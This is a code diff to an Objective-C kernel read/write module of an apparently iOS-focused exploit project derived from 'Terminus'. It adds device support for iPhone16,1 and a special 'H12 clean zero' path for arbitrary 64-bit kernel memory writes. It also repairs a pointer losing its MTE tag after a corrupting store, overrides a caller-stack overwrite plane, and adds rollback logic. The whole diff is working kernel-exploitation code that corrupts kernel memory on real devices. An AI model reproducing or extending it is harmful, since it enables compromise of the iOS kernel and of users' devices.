@@ -1,3 +1,8 @@
+// Part of Terminus, https://github.com/Revealer-team/Terminus
+// Copyright (C) 2026 Terminus contributors. License: GPL-3.0.
+// Modified for Cyanide since 2026-12-26. See PROVENANCE.txt and
+// LICENSE-Terminus-GPL-3.0.txt in Cyanide/terminus.
+
 #import "krw_internal.h"
 
 #import "kaslr_slide.h"
@@ -251,8 +256,21 @@ static BOOL UsesComposedExactWrite(const KRWTargetProfile *profile) {
 }
 
 static BOOL ProfileAcceptsCompletedModelLoad(const KRWTargetProfile *profile) {
+    // iPhone16,1 (15 Pro) shares the exact 24A446 kernelcache and H18 carrier
+    // with iPhone16,2 (15 Pro Max), so its model loads complete the same way.
     return profile && profile->machine &&
-        strcmp(profile->machine, "iPhone16,2") == 0;
+        (strcmp(profile->machine, "iPhone16,2") == 0 ||
+         strcmp(profile->machine, "iPhone16,1") == 0);
+}
+
+// H12's native zero carrier leaves parser residue in the target. The
+// unsigned-max store that follows hides it under a kernel pointer, but a small
+// value comes out wrong: on iPhone12,3/24B156, 0x2 landed as 0x8707 and 0x304
+// as 0x9a97. Clear the target through the residue-free direct route for those.
+static BOOL NeedsH12CleanZero(const KRWTargetProfile *profile,
+                              uint64_t value) {
+    return profile && profile->hwxCPUSubtype == 3 &&
+        profile->zeroMapCount == 1 && value != 0 && (value >> 48) == 0;
 }
 
 static NSString *ComposedExactWriteRoute(const KRWTargetProfile *profile) {
@@ -2967,6 +2985,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     return YES;
 }
 
+- (BOOL)h12CleanWrite64AtAddress:(uint64_t)address
+                           value:(uint64_t)value
+                      loadResult:(KRWModelLoadResult * _Nullable * _Nullable)loadResult
+                           error:(NSError **)error {
+    if (loadResult) *loadResult = nil;
+    return [self write64ExactAtAddress:address value:0 error:error] &&
+        [self write64MaxAtAddress:address value:value
+                       loadResult:loadResult error:error];
+}
+
 - (BOOL)write64ExactAtAddress:(uint64_t)address
                          value:(uint64_t)value
                          error:(NSError **)error {
@@ -2988,11 +3016,16 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
         const BOOL transientTargetZero = value != UINT64_MAX;
-        BOOL issued = transientTargetZero ?
+        const BOOL cleanZero = NeedsH12CleanZero(_profile, value);
+        BOOL issued = cleanZero ?
+            [self h12CleanWrite64AtAddress:address value:value
+                                loadResult:NULL error:error] :
+            transientTargetZero ?
             [self bootstrapWrite64AtAddress:address value:value error:error] :
             [self write64MaxAtAddress:address value:value error:error];
         if (!issued) return NO;
-        NSString *route = ComposedExactWriteRoute(_profile);
+        NSString *route = cleanZero ? @"h12_direct_zero_max" :
+            ComposedExactWriteRoute(_profile);
         // H18 loadModelData can return before the final mapped store is
         // visible. Its hardware-bounded completion window does not apply to
         // the synchronous H12 post-store reject.
@@ -3169,7 +3202,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // bytes, so the persistent caller-stack overwrite moves back two planes
     // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
     const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
-    const uint32_t callerProcedureLowPlane = h18ExactLayout ? 163 : 165;
+    // A profile can name the plane itself (iPhone14,5/24B156).
+    const uint32_t callerProcedureLowPlane =
+        _profile->exactCallerProcedureLowPlane
+            ? _profile->exactCallerProcedureLowPlane
+            : (h18ExactLayout ? 163 : 165);
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
     BOOL patched =
@@ -4150,6 +4187,51 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 cleanupError.localizedDescription] : @""]
                          code:84 error:error];
     }
+    // The H18 max carrier can touch the neighboring qword. When the primary
+    // cache data pointer sits there, it can lose its MTE tag and the frozen
+    // host_statistics64 copyout below faults in the kernel (Kernel tag check
+    // fault). Read the pointer back through the frozen ack cache (which never
+    // dereferences it) and put the original tagged/static pointer back before
+    // the host statistics call.
+    uint64_t pointerAfterFreeze = 0;
+    NSError *afterFreezeError = nil;
+    if (![self copyBulkReadAcknowledgedPointer:&pointerAfterFreeze
+                                        error:&afterFreezeError]) {
+        NSError *cleanupError = nil;
+        BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+        return [self fail:[NSString stringWithFormat:
+            @"bulk primary-cache pointer read after freeze failed: %@; cleanup=%@%@",
+            afterFreezeError.localizedDescription ?: @"unknown",
+            cleaned ? @"PASS" : @"FAIL",
+            cleanupError ? [NSString stringWithFormat:@" (%@)",
+                cleanupError.localizedDescription] : @""]
+                         code:84 error:error];
+    }
+    [self emit:[NSString stringWithFormat:
+        @"KBULK FREEZE_POINTER observed=%@ expected=%@",
+        Hex64(pointerAfterFreeze), Hex64(originalData)]];
+    if (pointerAfterFreeze != originalData) {
+        NSError *restoreError = nil;
+        BOOL restored = [self write64ExactAtAddress:primaryPointerField
+                                              value:originalData
+                                              error:&restoreError];
+        if (restored) {
+            restored = [self waitForBulkReadDataPointer:originalData
+                                                  phase:@"freeze-restore"
+                                                  error:&restoreError];
+        }
+        if (!restored) {
+            NSError *cleanupError = nil;
+            BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
+            return [self fail:[NSString stringWithFormat:
+                @"bulk primary-cache pointer restore failed: %@; cleanup=%@%@",
+                restoreError.localizedDescription ?: @"unknown",
+                cleaned ? @"PASS" : @"FAIL",
+                cleanupError ? [NSString stringWithFormat:@" (%@)",
+                    cleanupError.localizedDescription] : @""]
+                             code:84 error:error];
+        }
+    }
     NSData *frozen = HostStatisticsCacheCopy(
         _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
         &hostReturn, &hostCount);
@@ -4516,6 +4598,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         route = @"max-no-zero";
         issued = [self write64MaxAtAddress:address value:value
                                  loadResult:&maxResult error:&writeError];
+    } else if (NeedsH12CleanZero(_profile, value)) {
+        route = @"h12-direct-zero-max";
+        issued = [self h12CleanWrite64AtAddress:address value:value
+                                     loadResult:&maxResult
+                                          error:&writeError];
     } else if (UsesComposedExactWrite(_profile)) {
         route = ComposedExactWriteRoute(_profile);
         issued = [self bootstrapWrite64AtAddress:address value:value
@@ -4555,6 +4642,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         rollbackIssued = [self write64MaxAtAddress:address value:baseline
                                          loadResult:&rollbackMax
                                               error:&rollbackError];
+    } else if (NeedsH12CleanZero(_profile, baseline)) {
+        rollbackIssued = [self h12CleanWrite64AtAddress:address value:baseline
+                                             loadResult:&rollbackMax
+                                                  error:&rollbackError];
     } else if (UsesComposedExactWrite(_profile)) {
         rollbackIssued = [self bootstrapWrite64AtAddress:address
                                                    value:baseline
